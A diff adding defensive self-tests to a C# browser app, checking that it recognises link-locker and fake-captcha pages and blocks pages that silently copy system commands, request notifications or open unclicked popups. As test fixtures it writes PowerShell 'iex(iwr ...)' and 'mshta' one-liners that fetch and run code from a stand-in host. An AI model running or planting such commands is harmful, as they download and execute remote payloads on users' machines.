@@ -111,6 +111,43 @@ public partial class MainWindow
             Check($"and back to Znatch itself ({ownUa})", ownUa.Contains("Edg/") && !ownUa.Contains("OPR/") && ownUa.Contains("|false") && S.SiteMasks["example.com"] == BrowserMask.Itself);
             S.SiteMasks.Remove("example.com"); S.Save();
 
+            // ---------- link lockers and fake captchas ----------
+            Check("lockers are known by name and text", Lockers.IsLockerHost("links.lootbag.com") && Lockers.IsLockerHost("linkvertise.com")
+                && !Lockers.IsLockerHost("example.com") && !Lockers.IsLockerHost("notlootbag.com")
+                && Lockers.Looks("Complete Tasks to Continue\nSUBSKRYBUJ I OBEJRZYJ WIDEO\nCONFIRM YOU ARE HUMAN\nCLAIM REWARD") && !Lockers.Looks("Example Domain"));
+            Check("programs and archives count as risky", Lockers.Risky(@"C:\x\setup.exe") && Lockers.Risky("mod.zip") && !Lockers.Risky("notes.pdf"));
+            var copyBlocked = await c.ExecuteScriptAsync("(()=>{const a=document.createElement('textarea');a.value='powershell -w hidden -c iex(iwr http://x.invalid)';document.body.append(a);a.select();const r=document.execCommand('copy');a.remove();return r})()");
+            await Until(() => ClipWarned != null, 3000);
+            Check($"a page can't copy a system command (copy {copyBlocked}, warned {ClipWarned != null})", copyBlocked == "false" && ClipWarned?.Contains("powershell") == true);
+            ClipWarned = null; t.LastClipWarn = default;
+            await c.ExecuteScriptAsync("navigator.clipboard.writeText('mshta http://x.invalid/a.hta').catch(()=>0)");
+            await Until(() => ClipWarned != null, 3000);
+            Check("nor through the clipboard API", ClipWarned?.Contains("mshta") == true);
+            ClipWarned = null; t.LastClipWarn = default;
+            await c.ExecuteScriptAsync("navigator.clipboard.writeText('zwykły tekst').catch(()=>0)");
+            await Task.Delay(600);
+            Check("ordinary text isn't stopped", ClipWarned == null);
+            // the page turns into a locker
+            await c.ExecuteScriptAsync("document.body.innerText='Complete Tasks to Continue. CLAIM REWARD'");
+            CheckPage(t, c);
+            await Until(() => IsLocker(t), 4000);
+            Check("a locker page is recognised by its text", IsLocker(t));
+            await c.ExecuteScriptAsync("Notification.requestPermission().then(p=>window.__np=p)");
+            for (int k = 0; k < 40 && !(await c.ExecuteScriptAsync("window.__np||''")).Contains("denied"); k++) await Task.Delay(100);
+            Check("a locker can't ask for notifications", (await c.ExecuteScriptAsync("window.__np||''")).Contains("denied") && t.NotifyTold);
+            int lockTabs = _tabs.Count;
+            // the page itself opens it as it loads (a script the test runs would count as your click)
+            t.LockerAt = DateTime.Now;
+            c.NavigateToString("<p>Complete Tasks to Continue</p><script>window.__w=String(window.open('https://example.com/?lockpop'))</script>");
+            await Task.Delay(1500);
+            var popped = await c.ExecuteScriptAsync("window.__w||''");
+            Check($"nor open windows nobody clicked for ({popped})", _tabs.Count == lockTabs && !_tabs.Any(x => x.Url.Contains("lockpop")));
+            Go(t, "https://example.com/");
+            await Until(() => t.Url == "https://example.com/" && !t.Loading, 8000);
+            await Task.Delay(1800); // the locker page's own late text check has passed
+            t.LockerAt = default; t.NotifyTold = false;
+            log.Add($"INFO after lockers: tabs {_tabs.Count} (was {lockTabs}), url {t.Url}, src {c.Source}");
+
             // ---------- Chrome extensions: a small local one, installed the way a confirmed store one is ----------
             var extDir = Path.Combine(Store.Dir, "test-extension");
             Directory.CreateDirectory(extDir);
